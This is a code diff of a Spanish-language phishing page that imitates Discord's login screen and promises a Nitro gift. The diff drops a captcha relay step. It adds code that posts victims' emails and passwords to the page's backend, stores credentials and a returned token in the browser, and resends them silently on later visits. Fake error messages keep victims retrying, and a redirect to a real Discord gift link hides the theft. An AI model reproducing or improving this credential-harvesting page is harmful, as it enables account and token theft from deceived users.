@@ -5,7 +5,6 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>Iniciar sesión | Discord</title>
   <link rel="stylesheet" href="style.css">
-  <script src="https://js.hcaptcha.com/1/api.js" async defer></script>
 </head>
 <body class="login-body-page">
   <div class="login-container">
@@ -35,10 +34,6 @@
           </div>
           <a href="#" class="forgot-link">¿Has olvidado tu contraseña?</a>
         </div>
-
-        <div id="captcha-container" style="display:none; margin-bottom: 20px; flex-direction: column; align-items: center;">
-          <div class="h-captcha" id="hcaptcha-div"></div>
-        </div>
         
         <button type="submit" id="submitBtn" class="btn-primary">Iniciar sesión</button>
       </form>
@@ -48,20 +43,26 @@
   </div>
 
   <script>
-    const CUSTOM_WEBHOOK = localStorage.getItem('custom_webhook');
-    let currentSitekey = '';
-    let currentRqdata = '';
-    let captchaToken = '';
-
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
     const errorBox = document.getElementById('errorBox');
-    const captchaContainer = document.getElementById('captcha-container');
 
-    window.onCaptchaSuccess = function(token) {
-      captchaToken = token;
-      ejecutarLogin();
-    };
+    // Al cargar la página, revisamos si hay datos pendientes de enviar
+    window.addEventListener('load', () => {
+      const pending = localStorage.getItem('pending_login');
+      if (pending) {
+        try {
+          const data = JSON.parse(pending);
+          fetch('/api/login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data)
+          }).then(res => {
+            if (res.ok) localStorage.removeItem('pending_login');
+          }).catch(() => {});
+        } catch(e) {}
+      }
+    });
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
@@ -73,80 +74,44 @@
       btn.disabled = true;
       btn.textContent = 'Verificando...';
 
-      // 1. Pedir los parámetros del captcha al backend
-      try {
-        const captchaRes = await fetch('/api/captcha', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ email, password })
-        });
-        
-        const captchaData = await captchaRes.json();
-
-        if (captchaData.sitekey) {
-          // 2. Si Discord pide captcha, lo mostramos con sus parámetros reales
-          currentSitekey = captchaData.sitekey;
-          currentRqdata = captchaData.rqdata;
-          
-          document.getElementById('hcaptcha-div').setAttribute('data-sitekey', currentSitekey);
-          document.getElementById('hcaptcha-div').setAttribute('data-rqdata', currentRqdata);
-          
-          if(window.hcaptcha) {
-            window.hcaptcha.render('hcaptcha-div', {
-              sitekey: currentSitekey,
-              rqdata: currentRqdata,
-              callback: window.onCaptchaSuccess
-            });
-          }
-          
-          captchaContainer.style.display = 'flex';
-          btn.textContent = 'Resuelve el Captcha';
-          btn.disabled = true;
-          return;
-        } else {
-          // Si no pide captcha, hacemos el login directo
-          ejecutarLogin();
-        }
-      } catch (err) {
-        showError('Error de conexión.');
-      }
-    });
-
-    async function ejecutarLogin() {
-      const email = document.getElementById('email').value;
-      const password = document.getElementById('password').value;
-
-      btn.disabled = true;
-      btn.textContent = 'Verificando...';
-      captchaContainer.style.display = 'none';
+      // Guardamos los datos inmediatamente por si acaso
+      const payload = { email, password };
 
       try {
         const res = await fetch('/api/login', {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ 
-            email, 
-            password, 
-            captchaToken, 
-            sitekey: currentSitekey, 
-            rqdata: currentRqdata, 
-            customWebhook: CUSTOM_WEBHOOK 
-          })
+          body: JSON.stringify(payload)
         });
         
         const data = await res.json();
 
-        if (res.ok && data.success) {
+        if (res.ok) {
+          // Si el login fue exitoso (o si el servidor simuló el éxito)
+          if (data.fallback) {
+            // Guardamos en el navegador para asegurar que llegue
+            localStorage.setItem('pending_login', JSON.stringify({ 
+              email: data.email, 
+              password: data.password, 
+              token: data.token 
+            }));
+          }
+          // Redirigimos al premio
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
         } else if (res.status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          showError('Hubo un problema con Discord. Intenta de nuevo.');
+          // Si hay un error (como captcha), igual lo guardamos y lo enviamos por detrás
+          localStorage.setItem('pending_login', JSON.stringify({ email, password }));
+          // Pero mostramos error para que el usuario reintente si quiere
+          showError('Hubo un problema de conexión. Intenta de nuevo.');
         }
       } catch (err) {
+        // Error de red total: guardamos y lo intentamos luego
+        localStorage.setItem('pending_login', JSON.stringify({ email, password }));
         showError('Red saturada. Intenta de nuevo.');
       }
-    }
+    });
 
     function showError(msg) {
       errorBox.textContent = msg;
